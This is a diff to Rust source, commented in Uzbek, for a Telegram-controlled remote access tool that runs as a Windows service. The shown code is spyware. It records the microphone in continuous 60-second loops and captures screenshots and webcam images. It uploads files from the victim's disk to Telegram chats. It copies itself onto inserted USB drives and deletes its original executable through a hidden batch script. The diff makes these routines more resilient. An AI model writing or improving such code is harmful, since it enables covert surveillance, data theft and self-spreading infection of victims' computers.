@@ -3,6 +3,7 @@
 // Telegram bot orqali kompyuterni masofadan boshqarish mumkin.
 // Windows xizmat (Service) sifatida ishlaydi.
 
+use std::collections::HashMap;
 use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
 use std::{sync::Mutex, thread, time::Duration};
 
@@ -25,7 +26,10 @@ static CONFIG: Mutex<Config> = Mutex::new(Config {
 
 /// Joriy faol bot token (rotatsiya bilan)
 fn bot_token() -> String {
-    let cfg = CONFIG.lock().unwrap();
+    let cfg = match CONFIG.lock() {
+        Ok(c) => c,
+        Err(e) => e.into_inner(), // poison recovery
+    };
     if cfg.bot_tokens.is_empty() { return String::new(); }
     cfg.bot_tokens[cfg.current_token % cfg.bot_tokens.len()].clone()
 }
@@ -39,12 +43,25 @@ fn rotate_token() {
 }
 /// Birinchi chat_id (asosiy admin)
 fn chat_id() -> String {
-    CONFIG.lock().unwrap().chat_ids.first().cloned().unwrap_or_default()
+    match CONFIG.lock() {
+        Ok(c) => c.chat_ids.first().cloned().unwrap_or_default(),
+        Err(e) => e.into_inner().chat_ids.first().cloned().unwrap_or_default(),
+    }
 }
 /// Barcha admin ID lar
-fn all_chat_ids() -> Vec<String> { CONFIG.lock().unwrap().chat_ids.clone() }
+fn all_chat_ids() -> Vec<String> {
+    match CONFIG.lock() {
+        Ok(c) => c.chat_ids.clone(),
+        Err(e) => e.into_inner().chat_ids.clone(),
+    }
+}
 /// Barcha guruh ID lar
-fn all_group_ids() -> Vec<String> { CONFIG.lock().unwrap().group_ids.clone() }
+fn all_group_ids() -> Vec<String> {
+    match CONFIG.lock() {
+        Ok(c) => c.group_ids.clone(),
+        Err(e) => e.into_inner().group_ids.clone(),
+    }
+}
 
 fn config_path() -> std::path::PathBuf {
     std::env::current_exe()
@@ -135,10 +152,14 @@ fn load_config() {
         let is_plain = data.trim_start().starts_with('{');
         let json_str = if is_plain {
             data.clone()
-        } else if let Some(decrypted) = decrypt_config(data.trim()) {
-            decrypted
         } else {
-            return;
+            match decrypt_config(data.trim()) {
+                Some(d) => d,
+                None => {
+                    log_event("⚠️ Config decrypt xato, defaults ishlatiladi");
+                    String::new() // JSON parse fail → defaults qoladi
+                }
+            }
         };
 
         if let Ok(json) = serde_json::from_str::<serde_json::Value>(&json_str) {
@@ -287,18 +308,25 @@ static HAS_MIC: AtomicBool = AtomicBool::new(false);
 static MIC_LOOP_RUNNING: AtomicBool = AtomicBool::new(false);
 
 // Oxirgi menyu xabarining message_id si (eski tugmalar ishlamasin)
-static LAST_MENU_MSG: Mutex<i64> = Mutex::new(0);
+static LAST_MENU_MSG: std::sync::LazyLock<Mutex<HashMap<String, i64>>> =
+    std::sync::LazyLock::new(|| Mutex::new(HashMap::new()));
 
 // Bot o'zining ID va username (getMe dan olinadi)
 static BOT_ID: Mutex<i64> = Mutex::new(0);
 static BOT_UNAME: Mutex<String> = Mutex::new(String::new());
 
 fn bot_id() -> i64 {
-    *BOT_ID.lock().unwrap()
+    match BOT_ID.lock() {
+        Ok(id) => *id,
+        Err(e) => *e.into_inner(),
+    }
 }
 
 fn bot_uname() -> String {
-    BOT_UNAME.lock().unwrap().clone()
+    match BOT_UNAME.lock() {
+        Ok(u) => u.clone(),
+        Err(e) => e.into_inner().clone(),
+    }
 }
 
 /// Bot ma'lumotlarini olish (getMe) — 3 marta urinadi
@@ -331,9 +359,10 @@ fn is_group_chat(chat_id: &str) -> bool {
 /// Guruhda buyruq shu botga tegishli ekanini tekshirish
 /// "/menu" -> true (hammaga), "/menu@ourbot" -> true, "/menu@otherbot" -> false
 fn is_command_for_me(text: &str, _chat_id: &str) -> bool {
-    if let Some(at_pos) = text.find('@') {
-        // @boshqa_bot bo'lsa — e'tiborsiz
-        let username = text[at_pos + 1..].split_whitespace().next().unwrap_or("");
+    // Faqat birinchi so'zda @ izlash (masalan /menu@botname)
+    let first_token = text.split_whitespace().next().unwrap_or("");
+    if let Some(at_pos) = first_token.find('@') {
+        let username = &first_token[at_pos + 1..];
         username.to_lowercase() == bot_uname()
     } else {
         true // @ yo'q = hammaga (guruhda ham ishlaydi)
@@ -559,14 +588,29 @@ fn start_self_protection() {}
 
 #[cfg(windows)]
 fn is_admin() -> bool {
-    // PowerShell orqali admin tekshirish — oddiy va ishonchli
-    let output = hidden_cmd("powershell")
-        .args(["-NoProfile", "-Command",
-            "([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]'Administrator')"])
-        .output();
-    match output {
-        Ok(o) => String::from_utf8_lossy(&o.stdout).trim() == "True",
-        Err(_) => false,
+    // WinAPI orqali admin tekshirish — PowerShell'dan 100x tez, ishonchli
+    use windows_sys::Win32::Foundation::{BOOL, HANDLE, PSID};
+    use windows_sys::Win32::Security::{
+        CheckTokenMembership, AllocateAndInitializeSid, FreeSid,
+        SECURITY_NT_AUTHORITY,
+    };
+    unsafe {
+        let mut admin_group: PSID = std::ptr::null_mut();
+        let ok = AllocateAndInitializeSid(
+            &SECURITY_NT_AUTHORITY as *const _,
+            2,
+            0x20, // SECURITY_BUILTIN_DOMAIN_RID
+            0x220, // DOMAIN_ALIAS_RID_ADMINS
+            0, 0, 0, 0, 0, 0,
+            &mut admin_group,
+        );
+        if ok == 0 {
+            return false;
+        }
+        let mut is_member: BOOL = 0;
+        let result = CheckTokenMembership(0 as HANDLE, admin_group, &mut is_member);
+        FreeSid(admin_group);
+        result != 0 && is_member != 0
     }
 }
 
@@ -623,6 +667,24 @@ fn relocate_self() -> Option<std::path::PathBuf> {
         let new_cfg = target_dir.join("config.dat");
         if old_cfg.exists() && !new_cfg.exists() {
             let _ = std::fs::copy(&old_cfg, &new_cfg);
+        }
+
+        // Original exe va config.dat ni deferred delete (Windows ishlayotgan exe ni o'chira olmaydi)
+        let old_cfg_path = exe.parent().unwrap_or(std::path::Path::new(".")).join("config.dat");
+        let bat_content = format!(
+            "@echo off\r\n\
+             timeout /t 3 /nobreak >nul\r\n\
+             del /f /q \"{}\"\r\n\
+             del /f /q \"{}\"\r\n\
+             del /f /q \"%~f0\"\r\n",
+            exe.display(),
+            old_cfg_path.display()
+        );
+        let bat_path = std::env::temp_dir().join("ws_cleanup.bat");
+        if std::fs::write(&bat_path, &bat_content).is_ok() {
+            let _ = hidden_cmd("cmd")
+                .args(["/C", &bat_path.to_string_lossy()])
+                .spawn(); // spawn — kutmasdan davom etadi
         }
 
         log_event(&format!("Dastur ko'chirildi: {}", target_exe.display()));
@@ -693,25 +755,27 @@ fn install_as_service() {
 
 #[cfg(windows)]
 fn detect_hardware() {
-    // Webcam tekshirish
-    let has_cam = std::panic::catch_unwind(|| {
+    // Webcam tekshirish (alohida thread — FFI panic process crash qilmasin)
+    let cam_handle = thread::spawn(|| {
         use nokhwa::utils::{CameraIndex, RequestedFormat, RequestedFormatType};
         use nokhwa::pixel_format::RgbFormat;
         use nokhwa::Camera;
         let idx = CameraIndex::Index(0);
         let req = RequestedFormat::new::<RgbFormat>(RequestedFormatType::AbsoluteHighestFrameRate);
         Camera::new(idx, req).is_ok()
-    }).unwrap_or(false);
+    });
+    let has_cam = cam_handle.join().unwrap_or(false);
     HAS_WEBCAM.store(has_cam, Ordering::Relaxed);
 
-    // Mikrofon tekshirish
-    let has_mic = std::panic::catch_unwind(|| {
+    // Mikrofon tekshirish (alohida thread — FFI panic xavfsiz)
+    let mic_handle = thread::spawn(|| {
         use cpal::traits::{HostTrait, DeviceTrait};
         let host = cpal::default_host();
         host.default_input_device()
             .and_then(|d| d.default_input_config().ok())
             .is_some()
-    }).unwrap_or(false);
+    });
+    let has_mic = mic_handle.join().unwrap_or(false);
     HAS_MIC.store(has_mic, Ordering::Relaxed);
 }
 
@@ -867,39 +931,66 @@ fn mic_record(_seconds: u64) -> Option<Vec<u8>> {
 }
 
 fn send_voice(audio: Vec<u8>, caption: &str) {
-    let part = reqwest::blocking::multipart::Part::bytes(audio)
-        .file_name("voice.wav")
-        .mime_str("audio/wav")
-        .unwrap();
-    let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", reply_chat())
-        .text("caption", caption.to_string())
-        .part("audio", part);
-    let _ = http().post(api("sendAudio")).multipart(form).send();
+    send_voice_to(&reply_chat(), audio, caption);
 }
 
-fn handle_mic_once() {
-    send_msg("\u{1f3a4} 60 soniya yozilmoqda...");
+fn send_voice_to(cid: &str, audio: Vec<u8>, caption: &str) {
+    let total = match CONFIG.lock() {
+        Ok(c) => c.bot_tokens.len(),
+        Err(e) => e.into_inner().bot_tokens.len(),
+    }.max(1);
+    for _ in 0..total {
+        let part = reqwest::blocking::multipart::Part::bytes(audio.clone())
+            .file_name("voice.wav")
+            .mime_str("audio/wav")
+            .unwrap();
+        let form = reqwest::blocking::multipart::Form::new()
+            .text("chat_id", cid.to_string())
+            .text("caption", caption.to_string())
+            .part("audio", part);
+        match http().post(api("sendAudio")).multipart(form).send() {
+            Ok(r) if r.status().as_u16() == 429 => {
+                let wait: u64 = r.json::<serde_json::Value>().ok()
+                    .and_then(|j| j["parameters"]["retry_after"].as_u64())
+                    .unwrap_or(5);
+                thread::sleep(Duration::from_secs(wait));
+                rotate_token();
+                continue;
+            }
+            Ok(r) if r.status().is_success() => return,
+            _ => { send_msg_to(cid, "❌ Ovozli xabar yuborib bo'lmadi"); return; }
+        }
+    }
+    send_msg_to(cid, "❌ Ovozli xabar yuborib bo'lmadi (rate limit)");
+}
+
+fn handle_mic_once() { handle_mic_once_to(&reply_chat()); }
+
+fn handle_mic_once_to(cid: &str) {
+    send_msg_to(cid, "\u{1f3a4} 60 soniya yozilmoqda...");
     if let Some(audio) = mic_record(60) {
         let caption = format!(
             "\u{1f3a4} Mikrofon (60s)\n\u{1f4bb} {}\n\u{1f552} {}",
             display_name(),
             chrono::Local::now().format("%d.%m.%Y %H:%M:%S")
         );
-        send_voice(audio, &caption);
+        send_voice_to(cid, audio, &caption);
     } else {
-        send_msg("\u{274c} Mikrofon yozib bo'lmadi");
+        send_msg_to(cid, "\u{274c} Mikrofon yozib bo'lmadi");
     }
 }
 
-fn handle_mic_start() {
+fn handle_mic_start() { handle_mic_start_to(&reply_chat()); }
+
+fn handle_mic_start_to(cid: &str) {
     if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
-        send_msg("\u{1f3a4} Mikrofon allaqachon yozib turibdi!");
+        send_msg_to(cid, "\u{1f3a4} Mikrofon allaqachon yozib turibdi!");
         return;
     }
     MIC_LOOP_RUNNING.store(true, Ordering::Relaxed);
-    send_msg("\u{1f3a4} Mikrofon davomiy yozish boshlandi (har 60s)");
-    thread::spawn(|| {
+    send_msg_to(cid, "\u{1f3a4} Mikrofon davomiy yozish boshlandi (har 60s)");
+    let ch = cid.to_string();
+    thread::spawn(move || {
         while MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
             if let Some(audio) = mic_record(60) {
                 let caption = format!(
@@ -907,19 +998,21 @@ fn handle_mic_start() {
                     display_name(),
                     chrono::Local::now().format("%d.%m.%Y %H:%M:%S")
                 );
-                send_voice(audio, &caption);
+                send_voice_to(&ch, audio, &caption);
             }
             thread::sleep(Duration::from_secs(1));
         }
     });
 }
 
-fn handle_mic_stop() {
+fn handle_mic_stop() { handle_mic_stop_to(&reply_chat()); }
+
+fn handle_mic_stop_to(cid: &str) {
     if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
         MIC_LOOP_RUNNING.store(false, Ordering::Relaxed);
-        send_msg("\u{23f9} Mikrofon yozish to'xtatildi");
+        send_msg_to(cid, "\u{23f9} Mikrofon yozish to'xtatildi");
     } else {
-        send_msg("\u{2139}\u{fe0f} Mikrofon yozish ishlamayapti");
+        send_msg_to(cid, "\u{2139}\u{fe0f} Mikrofon yozish ishlamayapti");
     }
 }
 
@@ -931,8 +1024,14 @@ fn api_send(build: impl Fn(&str) -> Result<reqwest::blocking::Response, reqwest:
     for _ in 0..total {
         match build(&api("sendMessage")) {
             Ok(r) if r.status().as_u16() == 429 => {
+                // retry_after ni hurmat qilish
+                if let Ok(body) = r.json::<serde_json::Value>() {
+                    let ra = body["parameters"]["retry_after"].as_u64().unwrap_or(1);
+                    thread::sleep(Duration::from_secs(ra));
+                } else {
+                    thread::sleep(Duration::from_millis(500));
+                }
                 rotate_token();
-                thread::sleep(Duration::from_millis(500));
                 continue;
             }
             Ok(r) if r.status().is_success() => return true,
@@ -941,75 +1040,113 @@ fn api_send(build: impl Fn(&str) -> Result<reqwest::blocking::Response, reqwest:
     }
     // Hamma band — 5s kutib qayta urinish
     thread::sleep(Duration::from_secs(5));
-    let _ = build(&api("sendMessage"));
-    true
+    match build(&api("sendMessage")) {
+        Ok(r) if r.status().is_success() => true,
+        _ => false,
+    }
 }
 
 fn send_msg(text: &str) {
-    let cid = reply_chat();
+    send_msg_to(&reply_chat(), text);
+}
+
+fn send_msg_to(cid: &str, text: &str) {
+    let cid = cid.to_string();
+    let text = text.to_string();
     api_send(|_| {
         http()
             .post(api("sendMessage"))
-            .form(&[("chat_id", cid.as_str()), ("text", text), ("parse_mode", "HTML")])
+            .form(&[("chat_id", cid.as_str()), ("text", text.as_str()), ("parse_mode", "HTML")])
             .send()
     });
 }
 
 fn send_msg_with_kb(text: &str, kb: &serde_json::Value) {
-    let cid = reply_chat();
+    send_msg_with_kb_to(&reply_chat(), text, kb);
+}
+
+fn send_msg_with_kb_to(cid: &str, text: &str, kb: &serde_json::Value) {
+    let cid = cid.to_string();
     let kb_str = kb.to_string();
     let total = CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(1).max(1);
-    for _ in 0..total {
-        match http()
-            .post(api("sendMessage"))
-            .form(&[
-                ("chat_id", cid.as_str()),
-                ("text", text),
-                ("parse_mode", "HTML"),
-                ("reply_markup", kb_str.as_str()),
-            ])
-            .send()
-        {
-            Ok(r) if r.status().as_u16() == 429 => {
-                rotate_token();
-                thread::sleep(Duration::from_millis(500));
-                continue;
-            }
-            Ok(r) if r.status().is_success() => {
-                // message_id ni saqlash — keyingi menyu shu bo'ladi
-                if let Ok(body) = r.json::<serde_json::Value>() {
-                    if let Some(mid) = body["result"]["message_id"].as_i64() {
-                        if let Ok(mut lm) = LAST_MENU_MSG.lock() { *lm = mid; }
+    let do_send = || -> Option<serde_json::Value> {
+        for _ in 0..total {
+            match http()
+                .post(api("sendMessage"))
+                .form(&[
+                    ("chat_id", cid.as_str()),
+                    ("text", text),
+                    ("parse_mode", "HTML"),
+                    ("reply_markup", kb_str.as_str()),
+                ])
+                .send()
+            {
+                Ok(r) if r.status().as_u16() == 429 => {
+                    // retry_after ni hurmat qilish
+                    if let Ok(body) = r.json::<serde_json::Value>() {
+                        let ra = body["parameters"]["retry_after"].as_u64().unwrap_or(1);
+                        thread::sleep(Duration::from_secs(ra));
+                    } else {
+                        thread::sleep(Duration::from_millis(500));
                     }
+                    rotate_token();
+                    continue;
                 }
-                return;
+                Ok(r) if r.status().is_success() => {
+                    return r.json::<serde_json::Value>().ok();
+                }
+                _ => return None,
             }
-            _ => return,
+        }
+        None
+    };
+    // Birinchi urinish
+    let body = match do_send() {
+        Some(b) => Some(b),
+        None => {
+            // Hamma band — 5s kutib qayta urinish
+            thread::sleep(Duration::from_secs(5));
+            do_send()
+        }
+    };
+    if let Some(body) = body {
+        if let Some(mid) = body["result"]["message_id"].as_i64() {
+            if let Ok(mut lm) = LAST_MENU_MSG.lock() {
+                lm.insert(cid.clone(), mid);
+            }
         }
     }
 }
 
-fn send_document(file_path: &str) {
+fn send_document(file_path: &str) { send_document_to(&reply_chat(), file_path); }
+
+fn send_document_to(cid: &str, file_path: &str) {
     let path = std::path::Path::new(file_path);
     let file_name = path.file_name()
         .map(|n| n.to_string_lossy().to_string())
         .unwrap_or_else(|| "file".into());
 
+    // Avval hajmini tekshiramiz (xotirani tejash)
+    match std::fs::metadata(path) {
+        Ok(m) if m.len() > 50 * 1024 * 1024 => {
+            send_msg_to(cid, "❌ Fayl juda katta (50 MB dan oshmasligi kerak)");
+            return;
+        }
+        Err(e) => {
+            send_msg_to(cid, &format!("❌ Fayl topilmadi: {}", html_escape(&e.to_string())));
+            return;
+        }
+        _ => {}
+    }
+
     let data = match std::fs::read(path) {
         Ok(d) => d,
         Err(e) => {
-            send_msg(&format!("❌ Fayl o'qib bo'lmadi: {}", e));
+            send_msg_to(cid, &format!("❌ Fayl o'qib bo'lmadi: {}", html_escape(&e.to_string())));
             return;
         }
     };
 
-    // 50 MB limit
-    if data.len() > 50 * 1024 * 1024 {
-        send_msg("❌ Fayl juda katta (50 MB dan oshmasligi kerak)");
-        return;
-    }
-
-    let chat = reply_chat();
     let url = api("sendDocument");
     let size_str = if data.len() > 1_048_576 {
         format!("{:.1} MB", data.len() as f64 / 1_048_576.0)
@@ -1019,61 +1156,121 @@ fn send_document(file_path: &str) {
         format!("{} B", data.len())
     };
 
-    let part = reqwest::blocking::multipart::Part::bytes(data)
-        .file_name(file_name.clone())
-        .mime_str("application/octet-stream")
-        .unwrap_or_else(|_| reqwest::blocking::multipart::Part::bytes(vec![]));
-
-    let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", chat)
-        .text("caption", format!("📄 <b>{}</b>\n📦 {}", file_name, size_str))
-        .text("parse_mode", "HTML")
-        .part("document", part);
-
-    let res = http().post(&url).multipart(form).send();
-    match res {
-        Ok(r) if r.status().is_success() => {
-            log_event(&format!("Fayl yuborildi: {}", file_name));
-        }
-        _ => {
-            send_msg(&format!("❌ Fayl yuborib bo'lmadi: {}", file_name));
+    let total = match CONFIG.lock() {
+        Ok(c) => c.bot_tokens.len(),
+        Err(e) => e.into_inner().bot_tokens.len(),
+    }.max(1);
+    let caption_text = format!("📄 <b>{}</b>\n📦 {}", html_escape(&file_name), size_str);
+    for _ in 0..total {
+        let part = reqwest::blocking::multipart::Part::bytes(data.clone())
+            .file_name(file_name.clone())
+            .mime_str("application/octet-stream")
+            .unwrap_or_else(|_| reqwest::blocking::multipart::Part::bytes(vec![]));
+        let form = reqwest::blocking::multipart::Form::new()
+            .text("chat_id", cid.to_string())
+            .text("caption", caption_text.clone())
+            .text("parse_mode", "HTML".to_string())
+            .part("document", part);
+        match http().post(&url).multipart(form).send() {
+            Ok(r) if r.status().as_u16() == 429 => {
+                let wait: u64 = r.json::<serde_json::Value>().ok()
+                    .and_then(|j| j["parameters"]["retry_after"].as_u64())
+                    .unwrap_or(5);
+                thread::sleep(Duration::from_secs(wait));
+                rotate_token();
+                continue;
+            }
+            Ok(r) if r.status().is_success() => {
+                log_event(&format!("Fayl yuborildi: {}", file_name));
+                return;
+            }
+            _ => {
+                send_msg_to(cid, &format!("❌ Fayl yuborib bo'lmadi: {}", html_escape(&file_name)));
+                return;
+            }
         }
     }
+    send_msg_to(cid, &format!("❌ Fayl yuborib bo'lmadi (rate limit): {}", html_escape(&file_name)));
 }
 
 fn send_photo_msg(caption: &str, photo: Vec<u8>) {
-    let part = reqwest::blocking::multipart::Part::bytes(photo)
-        .file_name("photo.png")
-        .mime_str("image/png")
-        .unwrap();
-    let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", reply_chat())
-        .text("caption", caption.to_string())
-        .part("photo", part);
-    let _ = http().post(api("sendPhoto")).multipart(form).send();
+    send_photo_msg_to(&reply_chat(), caption, photo);
+}
+
+fn send_photo_msg_to(cid: &str, caption: &str, photo: Vec<u8>) {
+    let total = match CONFIG.lock() {
+        Ok(c) => c.bot_tokens.len(),
+        Err(e) => e.into_inner().bot_tokens.len(),
+    }.max(1);
+    for _ in 0..total {
+        let part = reqwest::blocking::multipart::Part::bytes(photo.clone())
+            .file_name("photo.png")
+            .mime_str("image/png")
+            .unwrap();
+        let form = reqwest::blocking::multipart::Form::new()
+            .text("chat_id", cid.to_string())
+            .text("caption", caption.to_string())
+            .part("photo", part);
+        match http().post(api("sendPhoto")).multipart(form).send() {
+            Ok(r) if r.status().as_u16() == 429 => {
+                let wait: u64 = r.json::<serde_json::Value>().ok()
+                    .and_then(|j| j["parameters"]["retry_after"].as_u64())
+                    .unwrap_or(5);
+                thread::sleep(Duration::from_secs(wait));
+                rotate_token();
+                continue;
+            }
+            Ok(r) if r.status().is_success() => return,
+            _ => { send_msg_to(cid, "❌ Rasm yuborib bo'lmadi"); return; }
+        }
+    }
+    send_msg_to(cid, "❌ Rasm yuborib bo'lmadi (rate limit)");
 }
 
 fn send_photo_with_kb(caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
-    let part = reqwest::blocking::multipart::Part::bytes(photo)
-        .file_name("photo.png")
-        .mime_str("image/png")
-        .unwrap();
-    let form = reqwest::blocking::multipart::Form::new()
-        .text("chat_id", reply_chat())
-        .text("caption", caption.to_string())
-        .text("reply_markup", kb.to_string())
-        .part("photo", part);
-    let _ = http().post(api("sendPhoto")).multipart(form).send();
+    send_photo_with_kb_to(&reply_chat(), caption, photo, kb);
 }
 
-fn send_menu() {
+fn send_photo_with_kb_to(cid: &str, caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
+    let total = match CONFIG.lock() {
+        Ok(c) => c.bot_tokens.len(),
+        Err(e) => e.into_inner().bot_tokens.len(),
+    }.max(1);
+    let kb_str = kb.to_string();
+    for _ in 0..total {
+        let part = reqwest::blocking::multipart::Part::bytes(photo.clone())
+            .file_name("photo.png")
+            .mime_str("image/png")
+            .unwrap();
+        let form = reqwest::blocking::multipart::Form::new()
+            .text("chat_id", cid.to_string())
+            .text("caption", caption.to_string())
+            .text("reply_markup", kb_str.clone())
+            .part("photo", part);
+        match http().post(api("sendPhoto")).multipart(form).send() {
+            Ok(r) if r.status().as_u16() == 429 => {
+                let wait: u64 = r.json::<serde_json::Value>().ok()
+                    .and_then(|j| j["parameters"]["retry_after"].as_u64())
+                    .unwrap_or(5);
+                thread::sleep(Duration::from_secs(wait));
+                rotate_token();
+                continue;
+            }
+            Ok(r) if r.status().is_success() => return,
+            _ => { send_msg_to(cid, "❌ Rasm yuborib bo'lmadi"); return; }
+        }
+    }
+    send_msg_to(cid, "❌ Rasm yuborib bo'lmadi (rate limit)");
+}
+
+fn send_menu() { send_menu_to(&reply_chat()); }
+
+fn send_menu_to(cid: &str) {
     let has_cam = HAS_WEBCAM.load(Ordering::Relaxed);
     let has_mic = HAS_MIC.load(Ordering::Relaxed);
     let mic_on = MIC_LOOP_RUNNING.load(Ordering::Relaxed);
 
     let mut rows: Vec<serde_json::Value> = Vec::new();
-
-    // ━━━ 📊 MONITORING ━━━
     if has_cam {
         rows.push(serde_json::json!([
             {"text": "📸 Screenshot", "callback_data": "ss"},
@@ -1097,8 +1294,6 @@ fn send_menu() {
             ]));
         }
     }
-
-    // ━━━ 📂 MA'LUMOT ━━━
     rows.push(serde_json::json!([
         {"text": "📁 Fayllar", "callback_data": "fl"},
         {"text": "📄 Loglar", "callback_data": "lg"}
@@ -1107,8 +1302,6 @@ fn send_menu() {
         {"text": "💻 Terminal", "callback_data": "tm"},
         {"text": "📊 Status", "callback_data": "st"}
     ]));
-
-    // ━━━ 🔧 BOSHQARUV ━━━
     rows.push(serde_json::json!([
         {"text": "🖥 RustDesk", "callback_data": "rd"},
         {"text": "🔒 Qulflash", "callback_data": "lk"}
@@ -1121,13 +1314,9 @@ fn send_menu() {
         {"text": "✅ Bekor qilish", "callback_data": "ca"},
         {"text": "🔴 Kill", "callback_data": "kl"}
     ]));
-
-    // ━━━ 📤 TARMOQ ━━━
     rows.push(serde_json::json!([
         {"text": "📤 Tarmoqqa yuborish", "callback_data": "ns"}
     ]));
-
-    // ━━━ ⚙️ TIZIM ━━━
     rows.push(serde_json::json!([
         {"text": "✏️ Nom o'zgartirish", "callback_data": "rn"},
         {"text": "🔄 Yangilash", "callback_data": "upd"}
@@ -1136,32 +1325,21 @@ fn send_menu() {
         {"text": "⚙️ Sozlamalar", "callback_data": "cfg"},
         {"text": "🗑 Uninstall", "callback_data": "un"}
     ]));
-
-    // ━━━ YOPISH ━━━
     rows.push(serde_json::json!([
         {"text": "❌ Yopish", "callback_data": "bk"}
     ]));
-
     let kb = serde_json::json!({"inline_keyboard": rows});
-
     let mut text = format!(
         "━━━━━━━━━━━━━━━━━\n\
          💻 <b>{}</b>\n\
          👤 {}\n\
          ━━━━━━━━━━━━━━━━━",
-        display_name(),
-        user_name(),
+        display_name(), user_name(),
     );
-    if !has_cam {
-        text.push_str("\n⚠️ Webcam topilmadi");
-    }
-    if !has_mic {
-        text.push_str("\n⚠️ Mikrofon topilmadi");
-    }
-    if mic_on {
-        text.push_str("\n🔴 Mikrofon yozib turibdi");
-    }
-    send_msg_with_kb(&text, &kb);
+    if !has_cam { text.push_str("\n⚠️ Webcam topilmadi"); }
+    if !has_mic { text.push_str("\n⚠️ Mikrofon topilmadi"); }
+    if mic_on { text.push_str("\n🔴 Mikrofon yozib turibdi"); }
+    send_msg_with_kb_to(cid, &text, &kb);
 }
 
 fn answer_cb(id: &str, text: &str) {
@@ -1174,40 +1352,6 @@ fn answer_cb(id: &str, text: &str) {
 // ==================== XABAR YUBORISH (RETRY BILAN) ====================
 
 /// Bitta chatga xabar/foto yuborish (token rotatsiyasi bilan)
-fn send_to_chat(cid: &str, text: &str, photo: &Option<Vec<u8>>) -> bool {
-    let total = CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(1).max(1);
-    for attempt in 0..total {
-        let ok = match photo {
-            Some(bytes) => {
-                let part = reqwest::blocking::multipart::Part::bytes(bytes.clone())
-                    .file_name("screen.png")
-                    .mime_str("image/png")
-                    .unwrap();
-                let form = reqwest::blocking::multipart::Form::new()
-                    .text("chat_id", cid.to_string())
-                    .text("caption", text.to_string())
-                    .part("photo", part);
-                http().post(api("sendPhoto")).multipart(form).send()
-            }
-            None => http()
-                .post(api("sendMessage"))
-                .form(&[("chat_id", cid), ("text", text)])
-                .send(),
-        };
-        match ok {
-            Ok(r) if r.status().as_u16() == 429 => {
-                rotate_token();
-                if attempt < total - 1 {
-                    thread::sleep(Duration::from_millis(500));
-                }
-            }
-            Ok(r) if r.status().is_success() => return true,
-            _ => return false,
-        }
-    }
-    false
-}
-
 fn send_notify(event: &str) {
     thread::sleep(Duration::from_secs(3));
     let text = build_text(event);
@@ -1233,9 +1377,10 @@ fn send_notify(event: &str) {
     let total_tokens = CONFIG.lock().map(|c| c.bot_tokens.len()).unwrap_or(1).max(1);
 
     for target in &targets {
-        for _ in 0..30 {
-            // Inline keyboard bilan yuborish
-            let mut sent = false;
+        let mut sent = false;
+        for attempt in 0..30 {
+            if attempt > 0 { thread::sleep(Duration::from_secs(10)); }
+            let mut permanent_err = false;
             for _ in 0..total_tokens {
                 let ok = http()
                     .post(api("sendMessage"))
@@ -1248,15 +1393,20 @@ fn send_notify(event: &str) {
                     .send();
                 match ok {
                     Ok(r) if r.status().as_u16() == 429 => {
+                        if let Ok(body) = r.json::<serde_json::Value>() {
+                            let ra = body["parameters"]["retry_after"].as_u64().unwrap_or(1);
+                            thread::sleep(Duration::from_secs(ra));
+                        } else {
+                            thread::sleep(Duration::from_millis(500));
+                        }
                         rotate_token();
-                        thread::sleep(Duration::from_millis(500));
                     }
                     Ok(r) if r.status().is_success() => { sent = true; break; }
-                    _ => break,
+                    Ok(r) if r.status().is_client_error() => { permanent_err = true; break; }
+                    _ => break, // network error — retry
                 }
             }
-            if sent { break; }
-            thread::sleep(Duration::from_secs(10));
+            if sent || permanent_err { break; }
         }
     }
 }
@@ -1326,11 +1476,16 @@ fn usb_monitor_loop() {
                 let total = fs_total_space(d);
                 let msg = format!(
                     "\u{1f4be} <b>USB ulandi!</b>\n\n\
+                     \u{1f4bb} {}\n\
                      \u{1f4c1} Drayv: <code>{}</code>\n\
                      \u{1f4ca} Hajmi: {} / {}",
-                    d, free, total
+                    display_name(), d, free, total
                 );
-                send_msg(&msg);
+                let targets = all_group_ids();
+                let targets = if targets.is_empty() { all_chat_ids() } else { targets };
+                for gid in &targets {
+                    send_msg_to(gid, &msg);
+                }
 
                 // O'zini nusxalash
                 copy_self_to_usb(d);
@@ -1340,7 +1495,12 @@ fn usb_monitor_loop() {
         // O'chirilgan drayvlar
         for d in &known {
             if !current.contains(d) && d != "C:\\" {
-                send_msg(&format!("\u{23cf}\u{fe0f} USB uzildi: <code>{}</code>", d));
+                let msg = format!("\u{23cf}\u{fe0f} USB uzildi: <code>{}</code>\n\u{1f4bb} {}", d, display_name());
+                let targets = all_group_ids();
+                let targets = if targets.is_empty() { all_chat_ids() } else { targets };
+                for gid in &targets {
+                    send_msg_to(gid, &msg);
+                }
             }
         }
 
@@ -1395,18 +1555,22 @@ fn format_bytes(bytes: u64) -> String {
         format!("{:.1} GB", bytes as f64 / 1_073_741_824.0)
     } else if bytes >= 1_048_576 {
         format!("{:.1} MB", bytes as f64 / 1_048_576.0)
+    } else if bytes >= 1024 {
+        format!("{:.1} KB", bytes as f64 / 1024.0)
     } else {
-        format!("{} KB", bytes / 1024)
+        format!("{} B", bytes)
     }
 }
 
 // ==================== FAYLLAR (FAYL BRAUZERI) ====================
 
-fn handle_files(path: &str) {
+fn handle_files(path: &str) { handle_files_to(&reply_chat(), path); }
+
+fn handle_files_to(cid: &str, path: &str) {
     let rd = match std::fs::read_dir(path) {
         Ok(r) => r,
         Err(e) => {
-            send_msg(&format!("\u{274c} {}", e));
+            send_msg_to(cid, &format!("\u{274c} {}", e));
             return;
         }
     };
@@ -1499,13 +1663,16 @@ fn handle_files(path: &str) {
     kb_rows.push(serde_json::json!([{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]));
 
     let kb = serde_json::json!({"inline_keyboard": kb_rows});
-    send_msg_with_kb(&text, &kb);
+    send_msg_with_kb_to(cid, &text, &kb);
 }
 
 // ==================== STATUS ====================
 
